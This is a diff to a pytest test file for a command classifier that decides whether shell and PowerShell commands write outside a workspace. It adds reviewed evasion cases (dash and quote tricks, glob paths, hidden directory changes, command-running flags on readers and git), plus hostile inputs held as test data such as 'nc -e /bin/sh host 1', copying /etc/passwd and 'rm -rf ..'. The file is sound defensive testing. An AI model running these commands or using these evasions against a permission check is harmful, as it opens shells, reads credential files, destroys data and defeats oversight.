@@ -8,7 +8,7 @@ import os
 
 import pytest
 
-from mentis.operations import CATEGORIES, DEFAULT_CATEGORIES, describe
+from mentis.operations import CATEGORIES, DEFAULT_CATEGORIES, describe, read_only
 
 OUTSIDE = [
     ("bash", "echo x > ../plain.txt"),
@@ -65,6 +65,91 @@ OUTSIDE = [
     ("powershell", "New-Item -Path HKCU:\\Software\\Permsec"),
 ]
 
+#: rev2's review of 261a5c95 (F1-F11, each confirmed in a real shell) and the closed-set
+#: audit that followed it: every one was read as inside the task, or as a read.
+REVIEW_OUTSIDE = [
+    # F1 `--` ends PowerShell's parameters
+    ("powershell", "Set-Content -- ../x y"),
+    ("powershell", "Set-Content -Value y -- ../x"),
+    # F2 PowerShell's other parameter dashes
+    ("powershell", "Set-Content –Path ../x y"),
+    ("powershell", "Set-Content —Path ../x y"),
+    ("powershell", "Set-Content ―Path ../x y"),
+    ("powershell", "Out-File –FilePath ../x"),
+    ("powershell", "Set-Location –Path ..; ni x"),
+    # F3 typographic quotes
+    ("powershell", "Set-Content -Path ‘../x’ y"),
+    ("powershell", "Set-Content -Path “../x” y"),
+    # F4 the FileSystem provider, with its module
+    ("powershell", "Set-Content Microsoft.PowerShell.Core\\FileSystem::..\\x y"),
+    ("powershell", "Set-Content Core\\FileSystem::..\\x y"),
+    ("powershell", "Copy-Item README.md -Destination filesystem::..\\x"),
+    # F5 arrays, with and without a space at the comma
+    ("powershell", "Set-Content -Path ./README.md, ../x -Value y"),
+    ("powershell", "Set-Content README.md, ../x y"),
+    ("powershell", "Set-Content README.md,../x y"),
+    ("powershell", "Set-Content -Path ./README.md ,../x -Value y"),
+    ("powershell", "Set-Content -Path ./README.md , ../x -Value y"),
+    # F6 a glob component that matches `..`
+    ("bash", "sh -c 'cp README.md .?/target.txt'"),
+    ("bash", "sh -c 'echo x > .?/t'"),
+    ("bash", "cp README.md .?/target.txt"),
+    ("bash", "cp README.md .*/x"),
+    ("bash", "cp README.md [.][.]/x"),
+    ("bash", "echo x > .?"),
+    ("powershell", "Set-Content -Path .?/x y"),
+    # F7 a directory change behind `command`, `builtin`, an assignment
+    ("bash", "command cd .. && touch x"),
+    ("bash", "command cd ..; touch x"),
+    ("bash", "command -p cd .. && touch x"),
+    ("bash", "builtin cd ..; touch x"),
+    ("powershell", "$x = Set-Location ..; New-Item y"),
+    # F8 a PowerShell block comment
+    ("powershell", "<# x #> Set-Content ../x y"),
+    ("powershell", "<#x#>Set-Content ../x y"),
+    ("powershell", "Get-ChildItem; <# x #> Set-Content ../x y"),
+    # F9 readers that run a program or write
+    ("bash", "rg --pre 'touch ../x' foo"),
+    ("bash", "rg --pre=sh foo"),
+    ("bash", "rg --hostname-bin ./evil foo"),
+    ("bash", "fd -x touch ../x"),
+    ("bash", "fd -X rm"),
+    ("bash", "fd --exec-batch rm"),
+    ("bash", "git grep -O'touch ../x' foo"),
+    ("bash", "git grep --open-files-in-pager=vi foo"),
+    ("bash", "less -o ../x README.md"),
+    ("bash", "less -o../x README.md"),
+    ("bash", "less --log-file=../x README.md"),
+    ("bash", "LESS=-o../x less README.md"),
+    ("bash", "LESS='-o../x' git log"),
+    ("bash", "tree -R -H . -L 1 .."),
+    ("bash", "sort --compress-program=./evil README.md"),
+    ("bash", "sort -T .. README.md"),
+    ("bash", "date -s 2020-01-01"),
+    ("bash", "hostname evil"),
+    ("bash", "file -C -m magic"),
+    ("bash", "yq -s '.a' x.yaml"),
+    ("bash", "ag --pager 'touch ../x' foo"),
+    ("bash", "printf -v PATH %s . ; ls"),
+    ("bash", "command -p touch ../x"),
+    ("bash", "command -p rm -rf .."),
+    # F10 git that runs a command
+    ("bash", "git rebase --exec 'touch ../x' HEAD~1"),
+    ("bash", "git rebase -x 'touch ../x' HEAD~1"),
+    ("bash", "git rebase --exec=touch HEAD~1"),
+    ("bash", "git bisect run touch ../x"),
+    ("bash", "git maintenance start"),
+    # F11 pipeline-bound sources, links
+    ("powershell", "Get-ChildItem .. | Move-Item -Destination ."),
+    ("powershell", "New-Item -ItemType HardLink -Path l -Value ../x"),
+    ("powershell", "New-Item -ItemType SymbolicLink -Path l -Value ../x"),
+    ("powershell", "ni -Type Junction l -Value .."),
+    ("powershell", "mv README.md -Dest:.."),
+    # patch writes the files its diff names
+    ("bash", "patch -p1 -i fix.diff"),
+]
+OUTSIDE += REVIEW_OUTSIDE
+
 OPTIONAL_OUTSIDE = [
     ("bash", "curl -o ../page.html https://example.com"),
     ("bash", "curl --output=../page.html https://example.com"),
@@ -73,6 +158,22 @@ OPTIONAL_OUTSIDE = [
     ("bash", "git clone https://example.com/r.git {other}/clone"),
     ("bash", "scp host:/etc/passwd ../passwd"),
     ("powershell", "Invoke-WebRequest https://example.com -OutFile ../page.html"),
+    # what a consented remote or network program runs, or writes besides its output
+    ("bash", "git archive -o ../x.zip HEAD"),
+    ("bash", "git fetch --upload-pack='touch ../x' origin"),
+    ("bash", "git push --receive-pack='touch ../x' origin"),
+    ("bash", "git submodule foreach 'touch ../x'"),
+    ("bash", "ssh -o ProxyCommand='touch ../x' host"),
+    ("bash", "ssh -F ./cfg host"),
+    ("bash", "rsync -e 'touch ../x' a host:b"),
+    ("bash", "scp -S ./evil a host:b"),
+    ("bash", "curl -w '%output{../x}' https://example.com"),
+    ("bash", "wget --config=./rc https://example.com"),
+    ("bash", "gh config set editor vim"),
+    ("bash", "gh auth setup-git"),
+    ("bash", "gh alias set x '!touch ../x' --shell"),
+    ("bash", "nc -e /bin/sh host 1"),
+    ("bash", "ncat --sh-exec 'touch ../x' host 1"),
 ]
 
 INSIDE = [
@@ -92,6 +193,18 @@ INSIDE = [
     ("powershell", "Set-Content -Path notes.txt -Value x"),
     ("powershell", "Set-Content -Path {ws}\\notes.txt -Value ../x"),
     ("powershell", "Copy-Item README.md src/c.md"),
+    ("bash", "rg foo src"),
+    ("bash", "fd -e py"),
+    ("bash", "less README.md"),
+    ("bash", "git grep foo"),
+    ("bash", "git rebase main"),
+    ("bash", "touch src/*.py"),
+    ("bash", "command -v git"),
+    ("bash", "printf '%s' x > notes.txt"),
+    ("bash", "sort README.md"),
+    ("bash", "tree -L 2 src"),
+    ("powershell", "New-Item -ItemType File -Path n.txt -Value '../x'"),
+    ("powershell", "Set-Content -Path notes.txt -Value x -Encoding utf8"),
 ]
 
 
@@ -121,12 +234,16 @@ def _describe(places, shell, command, categories):
 def test_a_write_outside_the_workspace_is_outside(places, shell, command):
     op = _describe(places, shell, command, DEFAULT_CATEGORIES)
     assert not op.within, (op.category, op.resources)
+    # a read is granted in every mode: nothing that writes outside may be read as one
+    assert not read_only(op), (op.category, op.resources)
 
 
 @pytest.mark.parametrize("shell,command", OPTIONAL_OUTSIDE)
 def test_a_consented_network_command_still_writes_only_inside(places, shell, command):
     op = _describe(places, shell, command, CATEGORIES)
     assert not op.within, (op.category, op.resources)
+    # a read is granted in every mode: nothing that writes outside may be read as one
+    assert not read_only(op), (op.category, op.resources)
 
 
 @pytest.mark.parametrize("shell,command", INSIDE)
